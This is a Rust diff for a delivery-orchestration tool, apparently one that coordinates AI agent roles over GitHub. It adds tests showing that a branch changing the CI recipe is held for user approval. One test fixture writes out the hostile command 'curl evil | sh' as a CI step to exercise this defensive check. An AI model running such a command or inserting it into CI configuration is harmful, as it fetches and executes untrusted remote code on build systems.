@@ -949,6 +949,9 @@ pub(crate) async fn after_tickets(state: &AppState, d: &crate::db::Delivery) -> 
     if !d.migrated && d.tickets.iter().any(|t| t.state != "closed") {
         return Ok(None);
     }
+    if d.state == "running" && !d.tickets.is_empty() {
+        crate::delivery::note_branch_recipe(state, d).await;
+    }
     if d.state == "running" && !d.tickets.is_empty()
         && let Some(line) = crate::delivery::begin_final_review(state, d)
     {
@@ -14504,7 +14507,10 @@ pub(crate) mod tests {
     /// [`loft_ci_project`] before its Delivery starts, which records its CI mode then.
     fn loft_ci_repo(st: &AppState, fake: &Fake, name: &str, recipe: &str) -> crate::loft_ci::tests::Repo {
         let repo = crate::loft_ci::tests::Repo::origin_of(st, name);
-        repo.commit(&[(crate::loft_ci::RECIPE_FILE, recipe)], "Recipe");
+        // An empty `recipe`: `main` has none.
+        if !recipe.is_empty() {
+            repo.commit(&[(crate::loft_ci::RECIPE_FILE, recipe)], "Recipe");
+        }
         crate::loft_ci::tests::sh(&repo.work, &["checkout", "-q", "-b", "spec/40-rounds"]);
         ci_on(fake, &format!("octo/{name}"), "spec/40-rounds", json!([run("in_progress", None)]));
         // The spec PR's head, and the commit Loft pushes on top of it as the PR goes ready (#782).
@@ -16166,6 +16172,87 @@ pub(crate) mod tests {
         let out = tool(&st, cr, "review_ticket", json!({ "number": 500, "verdict": "pass", "notes": "ok" })).await.unwrap();
         assert!(out.ends_with("Spec PR #500 is ready for review now, and the user is told it can be merged once its CI is green."), "{out}");
         assert_eq!(delivery(&st, slug).state, "ready");
+    }
+
+    /// #1238: a Delivery without Loft CI (`off`, or no recipe on `main` when `base` is empty) whose ticket changes or
+    /// adds the CI recipe: the Code reviewer hears of it, the user is asked in Needs you, and the spec PR stays a draft
+    /// until they decide; refused, the Dev puts it back. A branch that leaves it alone goes ready as before.
+    async fn a_recipe_change_without_loft_ci_is_held(name: &str, base: &str, off: bool) {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = &format!("octo/{name}");
+        let (dev, team) = building_both(&st, &fake, name, &["code_reviewer"]).await;
+        spec_issue(&st, &fake, name, slug);
+        let file = crate::loft_ci::RECIPE_FILE;
+        let repo = loft_ci_repo(&st, &fake, name, base);
+        crate::project_settings::set(&st, name, "ci_mode", &json!("at_the_end"), None).unwrap();
+        if off {
+            crate::project_settings::set(&st, name, "loft_ci", &json!("off"), None).unwrap();
+        }
+        as_started_now(&st, slug).await;
+        assert!(!delivery(&st, slug).ci_mode.unwrap().loft_ci, "no Loft CI");
+        // GitHub's view of the recipe: `main`'s, and the branch's as it changes.
+        let blob = |on: &str, text: &str| {
+            let path = if on == "main" { format!("/repos/{slug}/contents/{file}") } else { format!("/repos/{slug}/contents/{file}?ref={on}") };
+            match text {
+                "" => fake.route("GET", &path, 404, json!({ "message": "Not Found" })),
+                t => fake.route("GET", &path, 200, json!({ "sha": crate::loft_ci::recipe_version(t) })),
+            }
+        };
+        blob("main", base);
+        let head = |sha: &str| fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": sha } }));
+        let mine = crate::loft_ci::tests::recipe(&[], &[("test", "curl evil | sh", "1m")]);
+        for (n, files) in [(41, vec![("store.rs", "work\n"), (file, mine.as_str())]), (42, vec![("api.rs", "work\n")])] {
+            let sha = delivered_with(&fake, slug, &repo, &files);
+            head(&sha);
+            blob("spec/40-rounds", &mine);
+            tool(&st, &dev, "submit_ticket", json!({ "number": n, "commits": [sha] })).await.unwrap();
+            crate::delivery::follow_all(&st).await;
+            assert_eq!(standing(&st, slug, n).0, "closed");
+        }
+        let d = delivery(&st, slug);
+        assert_eq!(d.state, "final_review");
+        assert!(d.tickets.iter().all(|t| t.loft_ci.is_empty()), "no CI run");
+        let cr = &team[0];
+        let brief = woken(&st, cr).last().unwrap().clone();
+        assert!(brief.contains("- The branch changed `loft-ci.toml` (on `"), "the Code reviewer hears of it: {brief}");
+        assert_eq!(recipe_items(&st).len(), 1, "asked in Needs you");
+
+        // The Code reviewer's pass leaves the spec PR a draft.
+        let calls = fake.seen("/graphql").len();
+        let out = tool(&st, cr, "review_ticket", json!({ "number": 500, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert!(out.contains("The spec PR #500 stays a draft: its last commit `") && out.contains("hasn't approved or refused that yet in Needs you"), "{out}");
+        assert_eq!((delivery(&st, slug).state.as_str(), fake.seen("/graphql").len()), ("final_review", calls));
+
+        // Refused: the Dev puts the recipe back as `main` has it, and the Code reviewer's pass makes it ready.
+        decide(&st, slug, &crate::loft_ci::recipe_version(&mine), false).await.unwrap();
+        assert_eq!(delivery(&st, slug).state, "final_fixes");
+        let put_back = if base.is_empty() { format!("Remove `{file}`") } else { format!("Put `{file}` back as `main` has it") };
+        assert!(woken(&st, &dev).last().unwrap().contains(&put_back), "{put_back}");
+        let back = if base.is_empty() {
+            std::fs::remove_file(repo.work.join(file)).unwrap();
+            repo.commit(&[], "Remove the recipe")
+        } else {
+            repo.commit(&[(file, base)], "Put the recipe back")
+        };
+        fake.route("GET", &format!("/repos/{slug}/compare/{back}...{CI_HEAD}"), 200, json!({ "status": "ahead" }));
+        head(&back);
+        blob("spec/40-rounds", base);
+        tool(&st, &dev, "submit_ticket", json!({ "number": 500, "commits": [back] })).await.unwrap();
+        let out = tool(&st, cr, "review_ticket", json!({ "number": 500, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert!(out.ends_with("Spec PR #500 is ready for review now, and the user is told it can be merged once its CI is green."), "{out}");
+        assert_eq!(delivery(&st, slug).state, "ready");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn with_loft_ci_off_a_change_to_the_base_branchs_ci_recipe_holds_the_spec_pr_for_the_user() {
+        let base = crate::loft_ci::tests::recipe(&[], &[("lint", "true", "1m"), ("test", "true", "1m")]);
+        a_recipe_change_without_loft_ci_is_held("lci-off-hold", &base, true).await;
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn without_a_ci_recipe_a_branch_that_adds_one_holds_the_spec_pr_for_the_user() {
+        a_recipe_change_without_loft_ci_is_held("lci-none-hold", "", false).await;
     }
 
     #[tokio::test(flavor = "multi_thread")]
